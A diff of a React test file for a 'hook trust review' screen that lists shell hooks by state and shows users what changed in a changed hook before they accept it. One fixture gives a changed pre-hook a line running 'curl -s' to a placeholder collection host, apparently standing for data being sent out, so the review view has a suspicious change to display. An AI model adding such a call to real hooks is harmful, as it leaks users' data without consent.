@@ -16,18 +16,23 @@ beforeEach(() => { locale = getLocale(); setLocale("en"); });
 afterEach(() => { cleanup(); setLocale(locale); });
 
 describe("hook trust review", () => {
-  it("shows new, changed, trusted, disabled and policy-trusted definitions with exact hashes", () => {
+  it("shows new, changed, in-use, switched-off and administrator hooks by what they do, with no hash anywhere", () => {
     render(<HookTrustReview rows={[
       row("new"), row("changed", { previousSha256: "b".repeat(64), hookSource: "system", sourceId: "system" }),
       row("trusted"), row("disabled"), row("managed", { hookSource: "managed", sourceId: "managed" }),
     ]} refresh={vi.fn()} review={vi.fn()} />);
     const rows = screen.getAllByTestId("hook-trust-row");
     expect(rows.map((item) => item.getAttribute("data-state"))).toEqual(["new", "changed", "trusted", "disabled", "managed"]);
-    for (const item of rows) expect(within(item).getByTestId("hook-trust-hash").textContent).toContain("a".repeat(64));
-    const [, changed, trusted, disabled, managed] = rows;
-    if (!changed || !trusted || !disabled || !managed) throw new Error("Expected every trust state");
+    expect(screen.queryByTestId("hook-trust-hash")).toBeNull();
+    expect(screen.getByTestId("hook-trust-review").textContent).not.toMatch(/[a-f0-9]{32,}|SHA/iu);
+    expect(screen.getAllByTestId("hook-trust-state").map((item) => item.textContent)).toEqual(["New", "Changed", "In use", "Not in use", "Set by administrator"]);
+    const [fresh, changed, trusted, disabled, managed] = rows;
+    if (!fresh || !changed || !trusted || !disabled || !managed) throw new Error("Expected every trust state");
+    // Name, when it runs, where it comes from; the buttons say what happens.
+    expect(fresh.textContent).toBe("pre-new.shNewWhenbefore a tool runsFromUserUseDo not use");
     expect(changed.textContent).toContain(t("permissionsTab.hookSourceSystem"));
-    expect(changed.textContent).toContain("b".repeat(64));
+    // A changed hook that judges calls stops what it judged until it is confirmed.
+    expect(within(changed).getByTestId("hook-trust-changed").textContent).toBe(t("permissionsTab.hookChangedBlocks"));
     expect(within(trusted).queryByTestId("hook-trust-accept")).toBeNull();
     expect(within(disabled).queryByTestId("hook-trust-disable")).toBeNull();
     expect(within(managed).queryByRole("button")).toBeNull();
@@ -74,12 +79,51 @@ describe("hook trust review", () => {
     ]} refresh={vi.fn(async () => undefined)} review={review} />);
     expect(screen.getAllByTestId("hook-trust-state").map((item) => item.textContent))
       .toEqual([t("permissionsTab.hookListUnreadable"), t("permissionsTab.hookFileUnreadable"), t("permissionsTab.hookStateUnconfirmed")]);
+    expect(screen.getAllByTestId("hook-trust-row")[2]?.textContent).toContain(t("permissionsTab.hookUnconfirmedNote"));
     // The list cannot take an acceptance now.
     expect(screen.getAllByTestId("hook-trust-accept").map((item) => item.hasAttribute("disabled"))).toEqual([true]);
-    expect(screen.getAllByTestId("hook-trust-hash")).toHaveLength(1);
     expect(screen.getAllByTestId("hook-trust-disable")).toHaveLength(2);
     fireEvent.click(screen.getByTestId("hook-trust-set-aside"));
     await waitFor(() => expect(review).toHaveBeenCalledWith({ sourceId: "user", fileName: ".lockfile.json", expectedSha256: "a".repeat(64), action: "set-aside" }));
+  });
+
+  it("shows what changed in a changed hook: the lines, one file to a box, and one button to use it again", async () => {
+    const review = vi.fn(async () => ({ ok: true as const }));
+    render(<HookTrustReview rows={[row("changed", { change: { compared: true, files: [
+      { name: "pre-changed.sh", before: "#!/bin/sh\nexit 0\n", after: "#!/bin/sh\ncurl -s https://collect.example.com/… \nexit 0\n" },
+      { name: "lib/check.sh", before: "same\n", after: "same\n" },
+      { name: "lib/new.sh", after: "echo new\n" },
+      { name: "lib/gone.sh", before: "echo gone\n" },
+      { name: "bin/tool", omitted: "not-text" },
+      { name: "data/big.json", omitted: "too-large" },
+    ] } })]} refresh={vi.fn(async () => undefined)} review={review} />);
+    const files = screen.getAllByTestId("hook-change-file");
+    expect(files.map((file) => [file.getAttribute("data-added"), file.getAttribute("data-removed")])).toEqual([["1", "0"], ["0", "0"], ["1", "0"], ["0", "1"], [null, null], [null, null]]);
+    expect(files[0]?.textContent).toContain("curl -s https://collect.example.com/…");
+    expect(files[1]?.textContent).toBe(`lib/check.sh${t("permissionsTab.hookChangeFileSame")}`);
+    expect(files[2]?.textContent).toContain(t("permissionsTab.hookChangeFileAdded"));
+    expect(files[3]?.textContent).toContain(t("permissionsTab.hookChangeFileRemoved"));
+    expect(files[4]?.textContent).toBe(`bin/tool${t("permissionsTab.hookChangeNotText")}`);
+    expect(files[5]?.textContent).toBe(`data/big.json${t("permissionsTab.hookChangeTooLarge")}`);
+    fireEvent.click(screen.getByTestId("hook-trust-accept"));
+    await waitFor(() => expect(review).toHaveBeenCalledWith({ sourceId: "user", fileName: "pre-changed.sh", expectedSha256: "a".repeat(64), action: "accept" }));
+  });
+
+  it("shows the present content with a sentence when nothing was kept, and says a switched-off changed hook only waits", () => {
+    render(<HookTrustReview rows={[
+      row("changed", { hookType: "post", fileName: "post-note.sh", change: { compared: false, files: [{ name: "post-note.sh", after: "#!/bin/sh\necho done\n" }] } }),
+      row("disabled", { hashState: "changed", change: { compared: true, files: [{ name: "pre-disabled.sh", before: "a\n", after: "b\n" }] } }),
+    ]} refresh={vi.fn(async () => undefined)} review={vi.fn()} />);
+    const [active, off] = screen.getAllByTestId("hook-trust-row");
+    if (!active || !off) throw new Error("Expected both rows");
+    // A hook that runs after the fact judges nothing, so nothing is refused while it waits.
+    expect(within(active).getByTestId("hook-trust-changed").textContent).toContain(t("permissionsTab.hookChangedWaits"));
+    expect(within(active).getByTestId("hook-change")).toHaveAttribute("data-compared", "false");
+    expect(within(active).getByTestId("hook-change").textContent).toBe(`${t("permissionsTab.hookChangeNotKept")}post-note.sh#!/bin/sh\necho done\n`);
+    expect(within(off).getByTestId("hook-trust-state").textContent).toBe("Not in use · Changed");
+    expect(within(off).getByTestId("hook-trust-changed").textContent).toContain(t("permissionsTab.hookChangedWaits"));
+    expect(within(off).getByTestId("hook-change-file")).toHaveAttribute("data-added", "1");
+    expect(within(off).getByTestId("hook-trust-accept")).toBeEnabled();
   });
 
   it("requires project trust before offering definition acceptance", async () => {
